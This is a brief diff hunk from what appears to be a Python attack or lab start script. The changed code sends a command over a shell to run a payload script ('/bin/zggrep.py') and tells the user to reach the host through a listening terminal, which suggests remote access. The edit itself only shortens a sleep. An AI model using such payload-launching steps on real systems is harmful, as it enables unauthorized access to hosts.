@@ -68,7 +68,7 @@ try:
     shell.send(b"python /bin/zggrep.py")
     
     print("Payload has run, use the listening terminal to access host. Ending start script.")
-    time.sleep(10)
+    time.sleep(3)
     
 finally:
     # close the connection
